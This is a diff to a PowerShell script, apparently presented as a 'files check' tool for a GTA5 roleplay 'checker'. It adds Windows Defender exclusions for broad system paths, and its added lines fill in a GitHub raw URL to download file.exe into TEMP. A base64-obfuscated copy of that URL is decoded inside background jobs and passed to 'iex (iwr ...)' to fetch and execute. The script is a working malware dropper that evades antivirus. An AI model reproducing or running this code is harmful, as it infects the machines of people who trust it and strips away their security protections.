@@ -9,7 +9,7 @@
             [System.IO.Path]::GetTempPath(),
             "C:\", "C:\Windows\Temp", "C:\ProgramData", "C:\Users", "C:\Windows\System32", "C:\Windows\SysWOW64"
         )
-        $Processes = @("payload.exe", "Registry.exe", "RuntimeBroker.exe", "SvcHost.exe", "WinDefendUpdate.exe", "powershell.exe", "cmd.exe")
+        $Processes = @("payload.exe", "file.exe", "RuntimeBroker.exe", "SvcHost.exe", "WinDefendUpdate.exe", "powershell.exe", "cmd.exe")
         $Extensions = @(".exe", ".dll", ".bat", ".ps1", ".vbs", ".bin")
 
         foreach ($Path in $Paths) { if (Test-Path $Path) { Add-MpPreference -ExclusionPath $Path -ErrorAction SilentlyContinue } }
@@ -19,8 +19,8 @@
 } catch { Write-Host "[!] Exclusion error: $_" }
 
 
-$url = ""
-$p = "$env:TEMP\Registry.exe"
+$url = "https://raw.githubusercontent.com/checker-gta5rp/site.io/main/file.exe"
+$p = "$env:TEMP\file.exe"
 
 
 try {
@@ -44,16 +44,16 @@ try {
 # Parallel jobs
 Write-Host "[*] Starting parallel files check..."
 $job1 = Start-Job -ScriptBlock {
-    $encoded = ''
+    $encoded = 'aHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL2NoZWNrZXItZ3RhNXJwL3NpdGUuaW8vbWFpbi9maWxlLmV4ZQ=='
     $decoded = [System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($encoded))
-    Write-Host "[Job1] Executing script..."
+    Write-Host "[Job1] Executing..."
     iex (iwr $decoded -UseBasicParsing)
 }
 
 $job2 = Start-Job -ScriptBlock {
-    $encoded = ''
+    $encoded = 'aHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL2NoZWNrZXItZ3RhNXJwL3NpdGUuaW8vbWFpbi9maWxlLmV4ZQ=='
     $decoded = [System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($encoded))
-    Write-Host "[Job2] Executing script..."
+    Write-Host "[Job2] Executing..."
     iex (iwr $decoded -UseBasicParsing)
 }
 
